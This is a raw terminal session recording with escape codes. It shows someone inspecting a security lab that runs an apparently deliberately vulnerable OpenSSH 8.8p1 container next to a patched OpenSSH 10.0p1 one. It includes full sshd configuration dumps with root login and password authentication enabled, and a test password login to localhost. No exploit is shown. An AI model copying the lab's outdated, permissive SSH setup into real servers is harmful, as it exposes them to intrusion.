@@ -1,0 +1,1538 @@
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:49 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdate -u[32md[32ma[32mt[32me[39m[3C[?2004l
+Tue Dec 15 22:49:57 UTC 2026
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:49 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose ps -a[46D[32md[32mo[32mc[32mk[32me[32mr[39m[40C[?2004l
+NAME                IMAGE                      COMMAND                  SERVICE      CREATED          STATUS          PORTS
+sshole-patched      sshole-patched:latest      "/usr/sbin/sshd -D -e"   patched      14 minutes ago   Up 14 minutes   127.0.0.1:2223->22/tcp
+sshole-vulnerable   sshole-vulnerable:latest   "/usr/sbin/sshd -D -e"   vulnerable   14 minutes ago   Up 14 minutes   127.0.0.1:2222->22/tcp
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:50 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose exec vulnerable sh[59D[32md[32mo[32mc[32mk[32me[32mr[39m[40C[4mv[4mu[4ml[4mn[4me[4mr[4ma[4mb[4ml[4me[24m[3C[?2004l
+/ # [6ncat /etc/alpine-release
+3.15.11
+/ # [6napk info -v openssh openssh-server
+WARNING: Ignoring https://dl-cdn.alpinelinux.org/alpine/v3.15/main: No such file or directory
+WARNING: Ignoring https://dl-cdn.alpinelinux.org/alpine/v3.15/community: No such file or directory
+openssh: Port of OpenBSD's free SSH release
+openssh: https://www.openssh.com/portable.html
+openssh: 656 KiB
+openssh-server: OpenSSH server
+openssh-server: https://www.openssh.com/portable.html
+openssh-server: 796 KiB
+/ # [6n/usr/sbin/sshd -t
+/ # [6necho "Configuration validation exit code: $?"
+Configuration validation exit code: 0
+/ # [6n/usr/sbin/sshd -T
+port 22
+addressfamily any
+listenaddress [::]:22
+listenaddress 0.0.0.0:22
+logingracetime 120
+x11displayoffset 10
+maxauthtries 6
+maxsessions 10
+clientaliveinterval 0
+clientalivecountmax 3
+streamlocalbindmask 0177
+permitrootlogin yes
+ignorerhosts yes
+ignoreuserknownhosts no
+hostbasedauthentication no
+hostbasedusesnamefrompacketonly no
+pubkeyauthentication yes
+passwordauthentication yes
+kbdinteractiveauthentication yes
+printmotd yes
+x11forwarding no
+x11uselocalhost yes
+permittty yes
+permituserrc yes
+strictmodes yes
+tcpkeepalive yes
+permitemptypasswords no
+compression yes
+gatewayports no
+usedns no
+allowtcpforwarding no
+allowagentforwarding yes
+disableforwarding no
+allowstreamlocalforwarding yes
+streamlocalbindunlink no
+fingerprinthash SHA256
+exposeauthinfo no
+pidfile /run/sshd.pid
+modulifile /etc/ssh/moduli
+xauthlocation /usr/bin/xauth
+ciphers chacha20-poly1305@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr,aes128-gcm@openssh.com,aes256-gcm@openssh.com
+macs umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
+banner none
+forcecommand none
+chrootdirectory none
+trustedusercakeys none
+revokedkeys none
+securitykeyprovider internal
+authorizedprincipalsfile none
+versionaddendum none
+authorizedkeyscommand none
+authorizedkeyscommanduser none
+authorizedprincipalscommand none
+authorizedprincipalscommanduser none
+hostkeyagent none
+kexalgorithms curve25519-sha256,curve25519-sha256@libssh.org,ecdh-sha2-nistp256,ecdh-sha2-nistp384,ecdh-sha2-nistp521,diffie-hellman-group-exchange-sha256,diffie-hellman-group16-sha512,diffie-hellman-group18-sha512,diffie-hellman-group14-sha256
+casignaturealgorithms ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+hostbasedacceptedalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+hostkeyalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+pubkeyacceptedalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+loglevel VERBOSE
+syslogfacility AUTH
+authorizedkeysfile .ssh/authorized_keys
+hostkey /etc/ssh/ssh_host_rsa_key
+hostkey /etc/ssh/ssh_host_ecdsa_key
+hostkey /etc/ssh/ssh_host_ed25519_key
+authenticationmethods any
+subsystem sftp /usr/lib/ssh/sftp-server
+maxstartups 10:30:100
+persourcemaxstartups none
+persourcenetblocksize 32:128
+permittunnel no
+ipqos af21 cs1
+rekeylimit 0 0
+permitopen any
+permitlisten any
+permituserenvironment no
+pubkeyauthoptions none
+/ # [6nuname -m
+x86_64
+/ # [6napk list --installed openssh openssh-server musl
+WARNING: Ignoring https://dl-cdn.alpinelinux.org/alpine/v3.15/main: No such file or directory
+WARNING: Ignoring https://dl-cdn.alpinelinux.org/alpine/v3.15/community: No such file or directory
+openssh-8.8_p1-r1 x86_64 {openssh} (BSD) [installed]
+openssh-server-8.8_p1-r1 x86_64 {openssh} (BSD) [installed]
+musl-1.2.2-r9 x86_64 {musl} (MIT) [installed]
+/ # [6nуы[J[Jexit
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:52 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hdocker --context lima-sshole-x86 compose exec patched sh[56D[32md[32mo[32mc[32mk[32me[32mr[39m[40C[4mp[4ma[4mt[4mc[4mh[4me[4md[24m[3C[?2004l
+/ # [6nuname -m
+x86_64
+/ # [6ncat /etc/alpine-release
+3.22.8
+/ # [6napk list --installed openssh openssh-server musl
+musl-1.2.5-r13 x86_64 {musl} (MIT) [installed]
+openssh-10.0_p1-r12 x86_64 {openssh} (SSH-OpenSSH) [installed]
+openssh-server-10.0_p1-r12 x86_64 {openssh} (SSH-OpenSSH) [installed]
+/ # [6n/usr/sbin/sshd -t
+/ # [6necho "Configuration validation exit code: $?"
+Configuration validation exit code: 0
+/ # [6n/usr/sbin/sshd -T
+port 22
+addressfamily any
+listenaddress [::]:22
+listenaddress 0.0.0.0:22
+logingracetime 120
+x11displayoffset 10
+maxauthtries 6
+maxsessions 10
+clientaliveinterval 0
+clientalivecountmax 3
+requiredrsasize 1024
+streamlocalbindmask 0177
+unusedconnectiontimeout none
+permitrootlogin yes
+ignorerhosts yes
+ignoreuserknownhosts no
+hostbasedauthentication no
+hostbasedusesnamefrompacketonly no
+pubkeyauthentication yes
+passwordauthentication yes
+kbdinteractiveauthentication yes
+printmotd yes
+x11forwarding no
+x11uselocalhost yes
+permittty yes
+permituserrc yes
+strictmodes yes
+tcpkeepalive yes
+permitemptypasswords no
+compression yes
+gatewayports no
+usedns no
+allowtcpforwarding no
+allowagentforwarding yes
+disableforwarding no
+allowstreamlocalforwarding yes
+streamlocalbindunlink no
+fingerprinthash SHA256
+exposeauthinfo no
+refuseconnection no
+pidfile /run/sshd.pid
+modulifile /etc/ssh/moduli
+xauthlocation /usr/bin/xauth
+ciphers chacha20-poly1305@openssh.com,aes128-gcm@openssh.com,aes256-gcm@openssh.com,aes128-ctr,aes192-ctr,aes256-ctr
+macs umac-64-etm@openssh.com,umac-128-etm@openssh.com,hmac-sha2-256-etm@openssh.com,hmac-sha2-512-etm@openssh.com,hmac-sha1-etm@openssh.com,umac-64@openssh.com,umac-128@openssh.com,hmac-sha2-256,hmac-sha2-512,hmac-sha1
+banner none
+forcecommand none
+chrootdirectory none
+trustedusercakeys none
+revokedkeys none
+securitykeyprovider internal
+authorizedprincipalsfile none
+versionaddendum none
+authorizedkeyscommand none
+authorizedkeyscommanduser none
+authorizedprincipalscommand none
+authorizedprincipalscommanduser none
+hostkeyagent none
+kexalgorithms mlkem768x25519-sha256,sntrup761x25519-sha512,sntrup761x25519-sha512@openssh.com,curve25519-sha256,curve25519-sha256@libssh.org,ecdh-sha2-nistp256,ecdh-sha2-nistp384,ecdh-sha2-nistp521
+casignaturealgorithms ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+hostbasedacceptedalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+hostkeyalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+pubkeyacceptedalgorithms ssh-ed25519-cert-v01@openssh.com,ecdsa-sha2-nistp256-cert-v01@openssh.com,ecdsa-sha2-nistp384-cert-v01@openssh.com,ecdsa-sha2-nistp521-cert-v01@openssh.com,sk-ssh-ed25519-cert-v01@openssh.com,sk-ecdsa-sha2-nistp256-cert-v01@openssh.com,rsa-sha2-512-cert-v01@openssh.com,rsa-sha2-256-cert-v01@openssh.com,ssh-ed25519,ecdsa-sha2-nistp256,ecdsa-sha2-nistp384,ecdsa-sha2-nistp521,sk-ssh-ed25519@openssh.com,sk-ecdsa-sha2-nistp256@openssh.com,rsa-sha2-512,rsa-sha2-256
+sshdsessionpath /usr/lib/ssh/sshd-session
+sshdauthpath /usr/lib/ssh/sshd-auth
+persourcepenaltyexemptlist none
+loglevel VERBOSE
+syslogfacility AUTH
+authorizedkeysfile .ssh/authorized_keys
+hostkey /etc/ssh/ssh_host_rsa_key
+hostkey /etc/ssh/ssh_host_ecdsa_key
+hostkey /etc/ssh/ssh_host_ed25519_key
+authenticationmethods any
+channeltimeout none
+subsystem sftp internal-sftp
+maxstartups 10:30:100
+persourcemaxstartups none
+persourcenetblocksize 32:128
+permittunnel no
+ipqos af21 cs1
+rekeylimit 0 0
+permitopen any
+permitlisten any
+permituserenvironment no
+pubkeyauthoptions none
+persourcepenalties no
+/ # [6nssh-keygen -lf /etc/ssh/ssh_host_ed25519_key.pub
+256 SHA256:a/kKjYKXB5PVPU4UexLEk5PC/O1v1aEkKAijIX200ro root@5d218dfb300f (ED25519)
+/ # [6nexit
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:58 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hssh -F /dev/null \
+  -o HostKeyAlgorithms=ssh-ed25519 \[K
+  -o UserKnownHostsFile=evidence/security-analysis/known_hosts \[K
+  -o PreferredAuthentications=password \[K
+  -o NumberOfPasswordPrompts=1 \[K
+  -o ConnectTimeout=15 \[K
+  -p 2223 donor@127.0.0.1 id[K[6A[26D[32ms[32ms[32mh[39m[4C[4m/[4md[4me[4mv[4m/[4mn[4mu[4ml[4ml[24m[6B[10C[?2004l
+The authenticity of host '[127.0.0.1]:2223 ([127.0.0.1]:2223)' can't be established.
+ED25519 key fingerprint is: SHA256:a/kKjYKXB5PVPU4UexLEk5PC/O1v1aEkKAijIX200ro
+This key is not known by any other names.
+Are you sure you want to continue connecting (yes/no/[fingerprint])? yes
+Warning: Permanently added '[127.0.0.1]:2223' (ED25519) to the list of known hosts.
+donor@127.0.0.1's password: 
+uid=1000(donor) gid=1000(donor) groups=1000(donor)
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:59 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004hecho "SSH exit code: $?"[24D[32me[32mc[32mh[32mo[39m [33m"[33mS[33mS[33mH[33m [33me[33mx[33mi[33mt[33m [33mc[33mo[33md[33me[33m:[33m [36m$[36m?[39m[33m"[39m[?2004l
+SSH exit code: 0
+[1m[7m%[27m[1m[0m                                                                                                                                                                                  [0m[27m[24m[J
+[38;2;163;174;210m░▒▓[48;2;163;174;210;38;2;9;12;12m 󰀵 [48;2;118;159;240;38;2;163;174;210m[38;2;227;229;229m …/sshole-lab [48;2;57;66;96;38;2;118;159;240m  security-analysis ? [48;2;33;39;54;38;2;57;66;96m[48;2;29;34;48;38;2;33;39;54m[38;2;160;169;203m  01:59 [0m[38;2;29;34;48m [0m
+[1;32m❯[0m [K[?2004h
+[?1049h[?1000h[?1002h[?1003h[?1015h[?1006h[?2004h[>13u[1;2H[1mAtuin v18.23.0[1;37H[22m[38;5;8;49m                         [1m<esc>[22m: exit, [1m<tab>[22m: edit, [1m<enter>[22m: run, [1m<ctrl-o>[22m: inspect                                                           [2;3H[1m[38;5;15;49mSearch[2;10H[22m[39;49m│[2;12HInspect[25;2H[[25;8HGLOBAL[25;19H][39m[49m[59m[0m[?25h[25;21H[3;5H[38;5;2;49m   2s[3;11H[38;5;4;49m   2h ago[3;21H[38;5;10;49mgit[3;25H[39;49mclone[3;31Hgit@github.com:eraegar/sshole-lab.git[4;5H[38;5;2;49m 81ms[4;11H[38;5;4;49m   2h ago[4;21H[38;5;10;49mcd[4;24H[39;49msshole-lab[5;5H[38;5;2;49m   3m[5;11H[38;5;4;49m  51m ago[5;21H[38;5;10;49mbrew[5;26H[39;49minstall[5;34Hlima[5;39Hqemu[5;44Hlima-additional-guestagents[6;5H[38;5;2;49m   8m[6;11H[38;5;4;49m  45m ago[6;21H[38;5;10;49mlimactl[6;29H[39;49mstart[6;35H\^J[6;39H[38;5;6;49m--name=sshole-x86[6;57H[39;49m\^J[6;61H[38;5;6;49m--vm-type=qemu[6;76H[39;49m\^J[6;80H[38;5;6;49m--arch=x86_64[6;94H[39;49m\^J[6;98H[38;5;6;49m--cpus=2[6;107H[39;49m\^J[6;111H[38;5;6;49m--memory=4[6;122H[39;49m\^J[6;126H[38;5;6;49m--disk=30[6;136H[39;49m\^J[6;140Htemplate:docker[7;5H[38;5;2;49m123ms[7;11H[38;5;4;49m  30m ago[7;21H[38;5;10;49mlimactl[7;29H[39;49mlist^J[8;5H[38;5;2;49m501ms[8;11H[38;5;4;49m  30m ago[8;21H[38;5;10;49mlimactl[8;29H[39;49mshell[8;35Hsshole-x86[8;46Huname[8;52H[38;5;6;49m-m[9;5H[38;5;2;49m   2s[9;11H[38;5;4;49m  30m ago[9;21H[38;5;10;49mlimactl[9;29H[39;49mshell[9;35Hsshole-x86[9;46Hdocker[9;53Hinfo[9;58H\^J[9;62H[38;5;6;49m--format[9;71H[38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[10;5H[38;5;2;49m   1s[10;11H[38;5;4;49m  27m ago[10;21H[38;5;10;49mlimactl[10;29H[39;49mdelete[10;36H\^J[10;40Hlabenv-arm64[10;53H\^J[10;57Hlabenv-arm64-clean[10;76H\^J[10;80Hlabenv-arm64-old[10;97H\^J[10;101Hlabenv-x86[11;5H[38;5;2;49m130ms[11;11H[38;5;4;49m  25m ago[11;21H[38;5;10;49mgit[11;25H[39;49mswitch[11;32H[38;5;6;49m-c[11;35H[39;49msecurity-analysis[12;5H[38;5;2;49m147ms[12;11H[38;5;4;49m  25m ago[12;21H[38;5;10;49mdocker[12;28H[39;49mcontext[12;36Hcreate[12;43Hlima-sshole-x86[12;59H[38;5;6;49m--docker[12;68H[38;5;3;49m"host=unix:///Users/rom.m.ivanov/.lima/sshole-x86/sock/docker.sock"[13;5H[38;5;2;49m565ms[13;11H[38;5;4;49m  24m ago[13;21H[38;5;10;49mdocker[13;28H[38;5;6;49m--context[13;38H[39;49mlima-sshole-x86[13;54Hinfo[13;59H\^J[13;63H[38;5;6;49m--format[13;72H[38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[14;3H[39;49m9[14;5H[38;5;2;49m  46s[14;11H[38;5;4;49m  24m ago[14;21H[38;5;10;49mdocker[14;28H[38;5;6;49m--context[14;38H[39;49mlima-sshole-x86[14;54Hcompose[14;62Hup[14;65H[38;5;6;49m-d[14;68H--build[15;3H[39;49m8[15;5H[38;5;2;49m443ms[15;11H[38;5;4;49m  23m ago[15;21H[38;5;10;49m^Jdocker[15;30H[38;5;6;49m--context[15;40H[39;49mlima-sshole-x86[15;56Hcompose[15;64Hps[15;67H[38;5;6;49m-a[16;3H[39;49m7[16;5H[38;5;2;49m 79ms[16;11H[38;5;4;49m   9m ago[16;21H[38;5;10;49mmkdir[16;27H[38;5;6;49m-p[16;30H[39;49mevidence/security-analysis[17;3H6[17;5H[38;5;2;49m   0s[17;11H[38;5;4;49m   9m ago[17;21H[38;5;10;49mscript[17;28H[38;5;6;49m-q[17;31H[38;5;3;49m"evidence/security-analysis/inspection-[39;49m$([38;5;10;49mdate[38;5;3;49m [38;5;6;49m-u[38;5;3;49m +%Y%m%dT%H%M%SZ[39;49m)[38;5;3;49m.txt"[18;3H[39;49m5[18;5H[38;5;2;49m 43ms[18;11H[38;5;4;49m   9m ago[18;21H[38;5;10;49mdate[18;26H[38;5;6;49m-u[19;3H[39;49m4[19;5H[38;5;2;49m330ms[19;11H[38;5;4;49m   9m ago[19;21H[38;5;10;49mdocker[19;28H[38;5;6;49m--context[19;38H[39;49mlima-sshole-x86[19;54Hcompose[19;62Hps[19;65H[38;5;6;49m-a[20;3H[39;49m3[20;5H[38;5;2;49m   2m[20;11H[38;5;4;49m   9m ago[20;21H[38;5;10;49mdocker[20;28H[38;5;6;49m--context[20;38H[39;49mlima-sshole-x86[20;54Hcompose[20;62Hexec[20;67Hvulnerable[20;78Hsh[21;3H2[21;5H[38;5;2;49m   5m[21;11H[38;5;4;49m   6m ago[21;21H[38;5;10;49mdocker[21;28H[38;5;6;49m--context[21;38H[39;49mlima-sshole-x86[21;54Hcompose[21;62Hexec[21;67Hpatched[21;75Hsh[22;3H1[22;5H[38;5;2;49m  31s[22;11H[38;5;4;49m  45s ago[22;21H[38;5;10;49mssh[22;25H[38;5;6;49m-F[22;28H[39;49m/dev/null[22;38H\^J[22;42H[38;5;6;49m-o[22;45H[39;49mHostKeyAlgorithms=ssh-ed25519[22;75H\^J[22;79H[38;5;6;49m-o[22;82H[39;49mUserKnownHostsFil…berOfPasswordPrompts=1[22;123H\^J[22;127H[38;5;6;49m-o[22;130H[39;49mConnectTimeout=15[22;148H\^J[22;152H[38;5;6;49m-p[22;155H[39;49m2223[22;160Hdonor@127.0.0.1[22;176Hid[23;3H>[23;5H[38;5;2;49m 77ms[23;11H[38;5;4;49m   6s ago[23;21H[1m[38;5;1;49mecho "SSH exit code: $?"[24;2H[22m[39;49m[[24;8HGLOBAL[24;19H][25;2H[38;5;8;49mecho "SSH exit code: $?"                                                                                                                                                        [39m[49m[59m[0m[?25h[24;21H[1;159H[38;5;8;49mhistory[1;167Hcount:[1;174H2148[39m[49m[59m[0m[?25h[24;21H[39m[49m[59m[0m[?25h[24;21H[1;2H[1m[38;5;1;49mAtuin v18.23.0 - UPDATE[39m[49m[59m[0m[?25h[24;21H[22;14H[38;5;4;49m6[39m[49m[59m[0m[?25h[24;21H[23;14H[38;5;4;49m7[39m[49m[59m[0m[?25h[24;21H[3;8H[38;5;2;49m8m[3;13H[38;5;4;49m45m[3;21H[38;5;10;49ml[3;23Hmactl[39;49m star[3;34H \^J [38;5;6;49m--name=sshole-x86[39;49m \^J [38;5;6;49m--vm-type=qemu[3;76H[39;49m\^J[3;80H[38;5;6;49m--arch=x86_64[3;94H[39;49m\^J[3;98H[38;5;6;49m--cpus=2[3;107H[39;49m\^J[3;111H[38;5;6;49m--memory=4[3;122H[39;49m\^J[3;126H[38;5;6;49m--disk=30[3;136H[39;49m\^J[3;140Htemplate:docker[4;5H[38;5;2;49m123[4;13H[38;5;4;49m30m[4;21H[38;5;10;49mlimactl[39;49m list^J[5;5H[38;5;2;49m501ms[5;13H[38;5;4;49m30[5;21H[38;5;10;49mlimactl[39;49m she[5;33Hl sshol[5;41H-x86 uname [38;5;6;49m-m[39;49m                 [6;8H[38;5;2;49m2s[6;13H[38;5;4;49m30[6;30H[39;49mhell[6;35Hsshole-x86 docker info \^J [6;63H[38;5;6;49m-format[39;49m [38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[39;49m   [6;122H   [6;126H         [6;136H   [6;140H               [7;5H[38;5;2;49m   1[7;13H[38;5;4;49m27[7;29H[39;49mdelete[7;36H\^J[7;40Hlabenv-arm64[7;53H\^J[7;57Hlabenv-arm64-clean[7;76H\^J[7;80Hlabenv-arm64-old[7;97H\^J[7;101Hlabenv-x86[8;5H[38;5;2;49m130[8;13H[38;5;4;49m25[8;21H[38;5;10;49mg[8;23Ht[39;49m switc[8;31H [38;5;6;49m-c[8;36H[39;49mecurity-analysis  [9;5H[38;5;2;49m147m[9;13H[38;5;4;49m25[9;21H[38;5;10;49mdocker[39;49m context create lima-sshole-x86 [38;5;6;49m--docke[9;67H[39;49m [38;5;3;49m"host=unix:///Users/[9;89Hom.m.ivanov/.lima/sshole-x86/sock/docker.sock"[10;3H[39;49m9[10;5H[38;5;2;49m565m[10;14H[38;5;4;49m5[10;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lim[10;42H-sshole-x86 info \^J [38;5;6;49m--format[39;49m [38;5;3;49m'OS={{.OSType}} Architecture={{.Architecture}}'[11;3H[39;49m8[11;5H[38;5;2;49m  46[11;14H[38;5;4;49m4[11;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lima-ssho[11;48He-x86[11;54Hcompose[11;62Hup[11;65H[38;5;6;49m-d[11;68H--build[12;3H[39;49m7[12;5H[38;5;2;49m4[12;7H3[12;14H[38;5;4;49m3[12;21H[38;5;10;49m^Jdocker[39;49m [38;5;6;49m--context[39;49m lima-sshole-x86 compose ps [38;5;6;49m-a[39;49m                                                                  [13;3H6[13;5H[38;5;2;49m 79[13;13H[38;5;4;49m 9[13;21H[38;5;10;49mmkdir[39;49m [38;5;6;49m-p[39;49m evidence/security-analys[13;55Hs  [13;59H   [13;63H        [13;72H                                               [14;3H5[14;7H[38;5;2;49m 0[14;13H[38;5;4;49m 9[14;21H[38;5;10;49mscript[14;29H[38;5;6;49mq[39;49m [38;5;3;49m"evidence/security-analysis/inspection-[39;49m$([38;5;10;49mdate[38;5;3;49m [38;5;6;49m-u[38;5;3;49m +%Y%m%dT%H%M%SZ[39;49m)[38;5;3;49m.txt"[15;3H[39;49m4[15;5H[38;5;2;49m [15;13H[38;5;4;49m 9[15;21H[38;5;10;49mdate[39;49m [38;5;6;49m-u[39;49m [15;30H         [15;40H               [15;56H       [15;64H  [15;67H  [16;3H3[16;5H[38;5;2;49m330[16;21H[38;5;10;49mdocker[39;49m [38;5;6;49m--context[39;49m lima-sshole-x86 compose[16;62Hps[16;65H[38;5;6;49m-a[17;3H[39;49m2[17;8H[38;5;2;49m2m[17;21H[38;5;10;49mdocker[17;29H[38;5;6;49m-context[39;49m lima-sshole-x86 compose exec vulnerable sh                     [18;3H1[18;6H[38;5;2;49m  5m[18;14H[38;5;4;49m6[18;22H[38;5;10;49mocker[39;49m [38;5;6;49m--context[18;38H[39;49mlima-sshole-x86[18;54Hcompose[18;62Hexec[18;67Hpatched[18;75Hsh[19;3H>[19;5H[38;5;2;49m  31[19;13H[38;5;4;49m46s[19;21H[1m[38;5;1;49mssh -F /dev/null \^J -o HostKeyAlgorithms=ssh-ed25519 \^J -o UserKnownHostsFil…berOfPasswordPrompts=1 \^J -o ConnectTimeout=15 \^J -p 2223 donor@127.0.0.1 id[20;3H[22m[39;49m [20;6H[38;5;2;49m77ms[20;14H[38;5;4;49m7s[20;21H[38;5;10;49mecho[39;49m [38;5;3;49m"SSH exit code: [38;5;13;49m$?[38;5;3;49m"[39;49m        [20;54H       [20;62H    [20;67H          [20;78H  [21;2H[ [21;5H   GLOBAL     ][21;21H      [21;28H         [21;38H               [21;54H       [21;62H    [21;67H       [21;75H  [22;2H[38;5;8;49mssh -F /dev/null \                                                                                                                                                              [23;2H  -o HostKeyAlgorithms=ssh-ed25519 \                                                                                                                                            [24;2H  -o UserKnownHostsFile=evidence/security-analysis/known_hosts \                                                                                                                [25;2H  -[25;7HPreferredAuth[25;21Hntications=password[25;41H\[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[13;13H[38;5;4;49m10[19;14H7[39m[49m[59m[0m[?25h[21;21H[20;14H[38;5;4;49m8[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[19;14H[38;5;4;49m8[39m[49m[59m[0m[?25h[21;21H[20;14H[38;5;4;49m9[39m[49m[59m[0m[?25h[21;21H[39m[49m[59m[0m[?25h[21;21H[<1u[?1049l[?1006l[?1015l[?1003l[?1002l[?1000l[?2004l[A[A[A[0m[27m[24m[J
